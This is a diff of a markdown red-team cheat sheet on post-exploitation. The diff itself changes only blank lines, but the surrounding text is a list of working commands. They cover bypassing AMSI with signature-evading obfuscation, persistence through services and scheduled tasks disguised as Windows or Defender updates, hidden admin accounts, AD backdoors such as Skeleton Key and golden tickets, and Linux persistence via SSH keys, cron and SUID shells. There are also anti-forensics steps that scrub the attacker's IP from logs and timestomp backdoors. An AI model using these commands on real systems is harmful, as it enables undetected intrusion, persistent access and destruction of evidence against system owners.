@@ -27,8 +27,8 @@ Check `ip a`/`ipconfig /all` for dual-homing first. Native: `ssh -D 1080 -N -f u
 
 ## Defense evasion
 
-
 - **Enumerate defenses first:** `sc query windefend`, check Sysmon/EDR. Memory over disk — a raw msfvenom `.exe` on disk is caught by 99% of AV.
+
 ```powershell
 # AMSI/ETW patch (chunk/obfuscate the string — the literal is signatured)
 [Ref].Assembly.GetType('System.Management.Automation.AmsiUtils').GetField('amsiInitFailed','NonPublic,Static').SetValue($null,$true)
@@ -46,6 +46,7 @@ reg add "HKLM\...\Run" /v JavaUpdate /t REG_SZ /d "C:\Temp\p.exe" /f
 sc create WindowsUpdateSvc binpath= "cmd /k C:\Temp\p.exe" start= auto obj= LocalSystem
 schtasks /create /sc onstart /tn WindowsDefenderUpdate /tr C:\Temp\p.exe /ru SYSTEM /f
 ```
+
 Advanced: WMI event subscriptions, IFEO debugger hijack, COM hijack (HKCU CLSID), BITS jobs, RID hijack, sethc.exe swap, hidden admin (`net user support Pass123! /add` + SpecialAccounts UserList=0 + enable RDP). AD: Golden ticket (`impacket-ticketer`), DCSync-ACL backdoor, AdminSDHolder, DSRM sync, Skeleton Key, Sliver beacon (`generate beacon --http ... --jitter 10`). **Redundancy: two is one, one is none.**
 
 ## Linux & cloud persistence
@@ -55,24 +56,27 @@ echo "<PUBKEY>" >> ~/.ssh/authorized_keys                       # fastest
 (crontab -l 2>/dev/null; echo "@reboot /tmp/p.elf") | crontab -
 cp /bin/bash /var/tmp/.bash && chmod +s /var/tmp/.bash          # SUID → /var/tmp/.bash -p
 ```
+
 systemd `.service` (Restart=always), `.bashrc` append, APT `apt.conf.d` hook, MOTD, PAM poisoning, LKM rootkit (Diamorphine), web shells. Cloud: rogue AWS access key, `sts:AssumeRole` inline policy, Azure runbook; container escape via host mount.
 
 ## Covering tracks (anti-forensics)
 
-
 - **Never delete whole logs** (missing log = instant SOC alert). Surgically scrub only your artifacts.
+
 ```bash
 # Linux
 unset HISTFILE; export HISTSIZE=0; history -c
 sed -i '/<ATTACKER_IP>/d' /var/log/auth.log
 shred -zvu /tmp/linpeas.sh ; touch -r /bin/ls /tmp/payload.elf
 ```
+
 ```
 :: Windows — surgical, not "wevtutil cl"
 Invoke-Phant0m   (kill EventLog threads)   |  mimikatz event::drop
 sdelete64.exe -z -s -q C:\Temp\payload.exe ; del /q /f C:\Windows\Prefetch\PAYLOAD*.pf
 timestomp C:\Temp\backdoor.exe -f C:\Windows\System32\cmd.exe
 ```
+
 Timestomp backdoors to match legit files; clear PSReadLine/UserAssist/RDP history for your own session.
 
 ## References
